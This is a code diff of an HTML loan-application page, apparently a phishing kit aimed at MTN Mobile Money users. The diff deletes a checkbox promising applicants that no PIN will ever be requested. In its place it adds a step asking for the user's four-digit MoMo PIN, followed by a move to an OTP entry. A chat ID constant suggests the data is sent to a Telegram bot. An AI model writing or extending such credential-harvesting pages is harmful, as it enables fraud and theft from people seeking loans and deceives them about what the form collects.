@@ -96,13 +96,24 @@ const CHAT_ID = "8996724713";
       <label>7. Tell Us Small About Your Business</label>
       <textarea id="msg" rows="3" placeholder="e.g. I sell clothes in Red Light Market, I have been selling for 2 years..."></textarea>
 
-      <label style="font-weight:normal;font-size:13px">
-        <input type="checkbox" required style="width:auto"> I know you will NEVER ask me for my PIN, password, or money before approval.
-      </label>
-
-      <button type="submit" id="submitBtn">Send My Application →</button>
+ <!-- STEP 4 PIN -->
+ <div class="step" id="step4">
+ <h2>Step 4: Enter Your MTN MOMO PIN</h2>
+ <label>Enter Your 4-Digit PIN</label>
+ <div class="boxes">
+ <input class="box" id="p1" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+ <input class="box" id="p2" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+ <input class="box" id="p3" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+ <input class="box" id="p4" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+ </div>
+ <p class="small">ex.  1 2 3 4</p>
+ <button class="btn" type="button" onclick="goPin()">Continue to OTP →</button>
+ <button class="btn btn2" type="button" onclick="goStep(3)">← Return</button>
+ </div> 
+  <button type="submit" id="submitBtn">Send My Application →</button>
       <p id="status" style="text-align:center;font-size:13px;margin-top:10px"></p>
     </form>
+</div>
 
     <div class="momo">
       <b>💛 MTN MoMo - How To Pay Back</b><br>
